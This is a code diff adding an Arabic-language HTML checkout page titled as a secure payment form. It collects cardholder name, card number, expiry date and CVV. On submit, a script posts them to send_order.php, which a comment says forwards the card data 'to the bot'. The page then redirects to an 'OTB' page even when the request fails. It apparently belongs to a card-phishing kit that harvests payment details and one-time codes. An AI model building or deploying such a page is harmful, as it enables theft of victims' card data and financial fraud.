@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Checkout</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+        }
+        .payment-form {
+            background: #ffffff;
+            padding: 35px;
+            border-radius: 16px;
+            width: 380px;
+            max-width: 90%;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.2);
+        }
+        h2 {
+            text-align: center;
+            color: #2d3748;
+            margin-top: 0;
+            margin-bottom: 10px;
+        }
+        .payment-subtitle {
+            text-align: center;
+            color: #718096;
+            font-size: 14px;
+            margin-bottom: 15px;
+        }
+        .payment-icons {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 20px;
+            font-size: 38px;
+            margin-bottom: 25px;
+        }
+        .fa-cc-visa { color: #1a1f71; }
+        .fa-cc-mastercard { color: #eb001b; }
+        .fa-cc-amex { color: #007bc1; }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #4a5568;
+            font-weight: bold;
+            font-size: 14px;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            box-sizing: border-box;
+            border: 2px solid #e2e8f0;
+            border-radius: 10px;
+            font-size: 16px;
+            text-align: center;
+            transition: all 0.3s ease;
+            background-color: #f8fafc;
+        }
+        input:focus {
+            border-color: #667eea;
+            background-color: #ffffff;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.15);
+        }
+        .ltr-input {
+            direction: ltr;
+            letter-spacing: 1.5px;
+            font-family: monospace;
+            font-size: 17px;
+        }
+        .row {
+            display: flex;
+            gap: 15px;
+        }
+        .row > div {
+            flex: 1;
+        }
+        button {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, #28a745 0%, #20c997 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.2s;
+            margin-top: 10px;
+        }
+        button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 7px 14px rgba(40, 167, 69, 0.25);
+        }
+    </style>
+</head>
+<body>
+
+<div class="payment-form">
+    <h2>الدفع الآمن</h2>
+    <div class="payment-subtitle">ندعم الدفع عبر فيزا، ماستركارد، وأمريكان إكسبريس</div>
+    
+    <div class="payment-icons">
+        <i class="fa-brands fa-cc-visa" title="Visa"></i>
+        <i class="fa-brands fa-cc-mastercard" title="MasterCard"></i>
+        <i class="fa-brands fa-cc-amex" title="American Express"></i>
+    </div>
+
+    <form id="paymentForm">
+        <div class="form-group">
+            <label>اسم حامل البطاقة</label>
+            <input type="text" id="cardName" required placeholder="الاسم كما هو مكتوب على البطاقة">
+        </div>
+        
+        <div class="form-group">
+            <label>رقم البطاقة</label>
+            <input type="text" id="cardNumber" class="ltr-input" required placeholder="XXXX XXXX XXXX XXXX" inputmode="numeric">
+        </div>
+        
+        <div class="row">
+            <div class="form-group">
+                <label>تاريخ الانتهاء</label>
+                <input type="text" id="expireDate" class="ltr-input" maxlength="5" required placeholder="MM/YY" inputmode="numeric">
+            </div>
+            <div class="form-group">
+                <label>رمز الأمان (CVV)</label>
+                <input type="text" id="cvv" class="ltr-input" maxlength="4" required placeholder="CVV" inputmode="numeric">
+            </div>
+        </div>
+        
+        <button type="submit">تأكيد الدفع</button>
+    </form>
+</div>
+
+<script>
+    document.addEventListener('DOMContentLoaded', function() {
+        const cardInput = document.getElementById('cardNumber');
+        const expireInput = document.getElementById('expireDate');
+        const paymentForm = document.getElementById('paymentForm');
+
+        if (cardInput) {
+            cardInput.addEventListener('input', function (e) {
+                let value = e.target.value.replace(/\D/g, '').substring(0, 16);
+                let parts = [];
+                for (let i = 0; i < value.length; i += 4) {
+                    parts.push(value.substring(i, i + 4));
+                }
+                e.target.value = parts.join(' ');
+            });
+        }
+
+        if (expireInput) {
+            expireInput.addEventListener('input', function (e) {
+                let value = e.target.value.replace(/\D/g, '').substring(0, 4);
+                if (value.length >= 3) {
+                    e.target.value = value.slice(0, 2) + '/' + value.slice(2, 4);
+                } else {
+                    e.target.value = value;
+                }
+            });
+        }
+
+        if (paymentForm) {
+            paymentForm.addEventListener('submit', function(e) {
+                e.preventDefault();
+
+                const cardData = {
+                    cardName: document.getElementById('cardName').value,
+                    cardNumber: document.getElementById('cardNumber').value,
+                    expireDate: document.getElementById('expireDate').value,
+                    cvv: document.getElementById('cvv').value
+                };
+
+                // التقاط رقم الطلب من الرابط أو من الذاكرة المحلية
+                const urlParams = new URLSearchParams(window.location.search);
+                const orderId = urlParams.get('order_id') || localStorage.getItem('current_order_id') || 'ORD-00000';
+
+                // إرسال الحزمة الثانية (بيانات البطاقة) لوحدها للبوت
+                fetch('send_order.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        order_id: orderId,
+                        card: cardData
+                    })
+                })
+                .then(response => response.json())
+                .then(data => {
+                    // الانتقال لصفحة OTB وتمرير رقم الطلب معها
+                    window.location.href = 'OTB.html?order_id=' + orderId;
+                })
+                .catch(error => {
+                    window.location.href = 'OTB.html?order_id=' + orderId;
+                });
+            });
+        }
+    });
+</script>
+
+</body>
+</html>
